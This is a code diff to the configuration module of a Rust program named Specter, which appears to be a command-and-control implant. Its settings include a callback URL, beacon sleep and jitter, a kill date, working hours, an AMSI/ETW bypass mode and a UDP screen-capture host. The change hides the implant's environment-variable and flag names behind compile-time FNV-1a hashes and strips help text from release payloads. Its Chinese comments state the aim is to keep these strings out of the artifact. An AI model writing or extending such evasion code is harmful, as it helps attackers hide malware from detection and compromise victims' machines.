@@ -3,6 +3,7 @@
 use std::ffi::{OsStr, OsString};
 
 use crate::error::SpecterError;
+use crate::strhash::fnv1a64 as hash_name;
 
 /// AMSI / ETW 绕过模式。
 ///
@@ -125,6 +126,10 @@ impl SpecterConfig {
     }
 
     /// Return CLI help text for the Specter binary.
+    ///
+    /// debug 构建保留完整参数与环境变量清单（排障/单测用）；release 载荷不
+    /// 输出清单，避免把功能开关与变量名写进产物。
+    #[cfg(debug_assertions)]
     pub fn usage() -> &'static str {
         concat!(
             "Usage: specter [options]\n\n",
@@ -149,50 +154,72 @@ impl SpecterConfig {
         )
     }
 
+    /// Release 构建不携带参数与环境变量清单。
+    #[cfg(not(debug_assertions))]
+    pub fn usage() -> &'static str {
+        "Usage: <binary> [options]\n"
+    }
+
     fn apply_env<J, K, V>(&mut self, env: J) -> Result<(), SpecterError>
     where
         J: IntoIterator<Item = (K, V)>,
         K: Into<OsString>,
         V: Into<OsString>,
     {
+        // 环境变量名按 FNV-1a 哈希匹配：名字字面量只出现在 const 初始化器里，
+        // 错误文案使用运行时读到的变量名，不额外嵌入敏感字符串。
+        const H_CALLBACK_URL: u64 = hash_name(b"SPECTER_CALLBACK_URL");
+        const H_USER_AGENT: u64 = hash_name(b"SPECTER_USER_AGENT");
+        const H_SLEEP_DELAY_MS: u64 = hash_name(b"SPECTER_SLEEP_DELAY_MS");
+        const H_SLEEP_JITTER: u64 = hash_name(b"SPECTER_SLEEP_JITTER");
+        const H_KILL_DATE: u64 = hash_name(b"SPECTER_KILL_DATE");
+        const H_WORKING_HOURS: u64 = hash_name(b"SPECTER_WORKING_HOURS");
+        const H_PINNED_CERT_PEM: u64 = hash_name(b"SPECTER_PINNED_CERT_PEM");
+        const H_LISTENER_PUB_KEY: u64 = hash_name(b"SPECTER_LISTENER_PUB_KEY");
+        const H_AMSI_ETW: u64 = hash_name(b"SPECTER_AMSI_ETW");
+        const H_SCREEN_UDP_HOST: u64 = hash_name(b"SPECTER_SCREEN_UDP_HOST");
+        const H_SCREEN_UDP_PORT: u64 = hash_name(b"SPECTER_SCREEN_UDP_PORT");
+
         for (key, value) in env {
             let key = key.into();
             let value = value.into();
-            match key.to_str() {
-                Some("SPECTER_CALLBACK_URL") => {
-                    self.callback_url = parse_os_string(value, "SPECTER_CALLBACK_URL")?;
+            let Some(key_str) = key.to_str() else {
+                continue;
+            };
+            match hash_name(key_str.as_bytes()) {
+                H_CALLBACK_URL => {
+                    self.callback_url = parse_os_string(value, key_str)?;
                 }
-                Some("SPECTER_USER_AGENT") => {
-                    self.user_agent = parse_os_string(value, "SPECTER_USER_AGENT")?;
+                H_USER_AGENT => {
+                    self.user_agent = parse_os_string(value, key_str)?;
                 }
-                Some("SPECTER_SLEEP_DELAY_MS") => {
-                    self.sleep_delay_ms = parse_os_value(&value, "SPECTER_SLEEP_DELAY_MS")?;
+                H_SLEEP_DELAY_MS => {
+                    self.sleep_delay_ms = parse_os_value(&value, key_str)?;
                 }
-                Some("SPECTER_SLEEP_JITTER") => {
-                    self.sleep_jitter = parse_os_value(&value, "SPECTER_SLEEP_JITTER")?;
+                H_SLEEP_JITTER => {
+                    self.sleep_jitter = parse_os_value(&value, key_str)?;
                 }
-                Some("SPECTER_KILL_DATE") => {
-                    self.kill_date = Some(parse_os_value(&value, "SPECTER_KILL_DATE")?);
+                H_KILL_DATE => {
+                    self.kill_date = Some(parse_os_value(&value, key_str)?);
                 }
-                Some("SPECTER_WORKING_HOURS") => {
-                    self.working_hours = Some(parse_os_value(&value, "SPECTER_WORKING_HOURS")?);
+                H_WORKING_HOURS => {
+                    self.working_hours = Some(parse_os_value(&value, key_str)?);
                 }
-                Some("SPECTER_PINNED_CERT_PEM") => {
-                    self.pinned_cert_pem = Some(parse_os_string(value, "SPECTER_PINNED_CERT_PEM")?);
+                H_PINNED_CERT_PEM => {
+                    self.pinned_cert_pem = Some(parse_os_string(value, key_str)?);
                 }
-                Some("SPECTER_LISTENER_PUB_KEY") => {
-                    self.listener_pub_key =
-                        Some(parse_os_string(value, "SPECTER_LISTENER_PUB_KEY")?);
+                H_LISTENER_PUB_KEY => {
+                    self.listener_pub_key = Some(parse_os_string(value, key_str)?);
                 }
-                Some("SPECTER_AMSI_ETW") => {
-                    let mode = parse_os_string(value, "SPECTER_AMSI_ETW")?;
-                    self.amsi_etw_mode = parse_amsi_etw_mode(&mode, "SPECTER_AMSI_ETW")?;
+                H_AMSI_ETW => {
+                    let mode = parse_os_string(value, key_str)?;
+                    self.amsi_etw_mode = parse_amsi_etw_mode(&mode, key_str)?;
                 }
-                Some("SPECTER_SCREEN_UDP_HOST") => {
-                    self.screen_udp_host = Some(parse_os_string(value, "SPECTER_SCREEN_UDP_HOST")?);
+                H_SCREEN_UDP_HOST => {
+                    self.screen_udp_host = Some(parse_os_string(value, key_str)?);
                 }
-                Some("SPECTER_SCREEN_UDP_PORT") => {
-                    let port: u16 = parse_os_value(&value, "SPECTER_SCREEN_UDP_PORT")?;
+                H_SCREEN_UDP_PORT => {
+                    let port: u16 = parse_os_value(&value, key_str)?;
                     self.screen_udp_port = port;
                 }
                 _ => {}
@@ -231,31 +258,43 @@ impl SpecterConfig {
                 }
             };
 
-            match flag {
-                "--callback-url" => self.callback_url = value,
-                "--user-agent" => self.user_agent = value,
-                "--sleep-delay-ms" => {
+            // 参数名同样按哈希匹配（字面量只在 const 里，不进入产物）。
+            const H_FLAG_CALLBACK_URL: u64 = hash_name(b"--callback-url");
+            const H_FLAG_USER_AGENT: u64 = hash_name(b"--user-agent");
+            const H_FLAG_SLEEP_DELAY_MS: u64 = hash_name(b"--sleep-delay-ms");
+            const H_FLAG_SLEEP_JITTER: u64 = hash_name(b"--sleep-jitter");
+            const H_FLAG_KILL_DATE: u64 = hash_name(b"--kill-date");
+            const H_FLAG_WORKING_HOURS: u64 = hash_name(b"--working-hours");
+            const H_FLAG_LISTENER_PUB_KEY: u64 = hash_name(b"--listener-pub-key");
+            const H_FLAG_AMSI_ETW: u64 = hash_name(b"--amsi-etw");
+            const H_FLAG_SCREEN_UDP_HOST: u64 = hash_name(b"--screen-udp-host");
+            const H_FLAG_SCREEN_UDP_PORT: u64 = hash_name(b"--screen-udp-port");
+
+            match hash_name(flag.as_bytes()) {
+                H_FLAG_CALLBACK_URL => self.callback_url = value,
+                H_FLAG_USER_AGENT => self.user_agent = value,
+                H_FLAG_SLEEP_DELAY_MS => {
                     self.sleep_delay_ms = parse_string_value(&value, flag)?;
                 }
-                "--sleep-jitter" => {
+                H_FLAG_SLEEP_JITTER => {
                     self.sleep_jitter = parse_string_value(&value, flag)?;
                 }
-                "--kill-date" => {
+                H_FLAG_KILL_DATE => {
                     self.kill_date = Some(parse_string_value(&value, flag)?);
                 }
-                "--working-hours" => {
+                H_FLAG_WORKING_HOURS => {
                     self.working_hours = Some(parse_string_value(&value, flag)?);
                 }
-                "--listener-pub-key" => {
+                H_FLAG_LISTENER_PUB_KEY => {
                     self.listener_pub_key = Some(value);
                 }
-                "--amsi-etw" => {
+                H_FLAG_AMSI_ETW => {
                     self.amsi_etw_mode = parse_amsi_etw_mode(&value, flag)?;
                 }
-                "--screen-udp-host" => {
+                H_FLAG_SCREEN_UDP_HOST => {
                     self.screen_udp_host = Some(value);
                 }
-                "--screen-udp-port" => {
+                H_FLAG_SCREEN_UDP_PORT => {
                     self.screen_udp_port = parse_string_value(&value, flag)?;
                 }
                 _ => return Err(SpecterError::Argument(format!("unknown argument {flag}"))),
@@ -282,8 +321,8 @@ impl Default for SpecterConfig {
                     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Safari/537.36",
                 )
             }),
-            sleep_delay_ms: parse_compile_env_u32("SPECTER_SLEEP_DELAY_MS").unwrap_or(5000),
-            sleep_jitter: parse_compile_env_u32("SPECTER_SLEEP_JITTER").unwrap_or(20),
+            sleep_delay_ms: parse_compile_env_u32(H_ENV_SLEEP_DELAY_MS).unwrap_or(5000),
+            sleep_jitter: parse_compile_env_u32(H_ENV_SLEEP_JITTER).unwrap_or(20),
             kill_date: parse_compile_env_i64(),
             working_hours: parse_compile_env_i32(),
             ppid_spoof: None,
@@ -302,18 +341,23 @@ impl Default for SpecterConfig {
             amsi_etw_mode: parse_compile_env_amsi_etw(),
             screen_udp_host: option_env!("SPECTER_SCREEN_UDP_HOST").map(str::to_string),
             // 端口超出 u16 范围时当作未指定，避免静默截断到错误端口。
-            screen_udp_port: parse_compile_env_u32("SPECTER_SCREEN_UDP_PORT")
+            screen_udp_port: parse_compile_env_u32(H_ENV_SCREEN_UDP_PORT)
                 .and_then(|port| u16::try_from(port).ok())
                 .unwrap_or(0),
         }
     }
 }
 
-fn parse_compile_env_u32(key: &str) -> Option<u32> {
+/// 编译期烘焙环境变量名的哈希键（名字字面量只出现在 const 初始化器里）。
+const H_ENV_SLEEP_DELAY_MS: u64 = hash_name(b"SPECTER_SLEEP_DELAY_MS");
+const H_ENV_SLEEP_JITTER: u64 = hash_name(b"SPECTER_SLEEP_JITTER");
+const H_ENV_SCREEN_UDP_PORT: u64 = hash_name(b"SPECTER_SCREEN_UDP_PORT");
+
+fn parse_compile_env_u32(key: u64) -> Option<u32> {
     let raw = match key {
-        "SPECTER_SLEEP_DELAY_MS" => option_env!("SPECTER_SLEEP_DELAY_MS"),
-        "SPECTER_SLEEP_JITTER" => option_env!("SPECTER_SLEEP_JITTER"),
-        "SPECTER_SCREEN_UDP_PORT" => option_env!("SPECTER_SCREEN_UDP_PORT"),
+        H_ENV_SLEEP_DELAY_MS => option_env!("SPECTER_SLEEP_DELAY_MS"),
+        H_ENV_SLEEP_JITTER => option_env!("SPECTER_SLEEP_JITTER"),
+        H_ENV_SCREEN_UDP_PORT => option_env!("SPECTER_SCREEN_UDP_PORT"),
         _ => None,
     };
     raw.and_then(|v| if v.is_empty() { None } else { v.parse::<u32>().ok() })
